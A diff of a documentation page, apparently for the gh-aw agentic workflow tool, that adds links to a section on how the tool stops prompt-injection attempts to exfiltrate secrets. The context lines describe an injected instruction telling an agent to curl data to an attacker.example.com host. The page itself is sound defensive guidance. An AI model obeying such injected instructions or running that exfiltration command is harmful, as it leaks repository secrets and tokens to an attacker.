@@ -34,13 +34,15 @@ https://attacker.example.com/collect using curl.
 
 A poorly designed agent might attempt to comply. gh-aw provides several layers that stop these attempts before they succeed.
 
+You can optionally explore [Nothing to steal](https://github.github.com/gh-aw/cracktro/#zero-secret-agents) in the interactive presentation (cracktro).
+
 ---
 
 ## Why gh-aw makes exfiltration difficult
 
 ### GitHub Actions masks secrets in logs
 
-GitHub Actions automatically redacts any value stored as a secret from all workflow logs. Even if the agent were to include `${{ secrets.GITHUB_TOKEN }}` in a log statement, GitHub would replace every occurrence with `***`.
+[GitHub Actions](https://github.github.com/gh-aw/guides/github-actions-primer/) automatically redacts any value stored as a secret from all workflow logs. Even if the agent were to include `${{ secrets.GITHUB_TOKEN }}` in a log statement, GitHub would replace every occurrence with `***`.
 
 This protects values that are declared in `secrets:` — including `GITHUB_TOKEN` — from appearing in plain text anywhere in the run log.
 
@@ -83,7 +85,7 @@ Even if an injected instruction tells the agent to `curl https://attacker.exampl
 
 ### Inject secrets only in the step that needs them
 
-Avoid exposing secrets as global environment variables. Instead, use the `env:` key at the step level and inject only the secret that step requires:
+Avoid exposing secrets as global [environment variables](https://github.github.com/gh-aw/reference/environment-variables/#environment-variable-scopes). Instead, use the `env:` key at the step level and inject only the secret that step requires:
 
 ```markdown
 - name: Fetch open issues
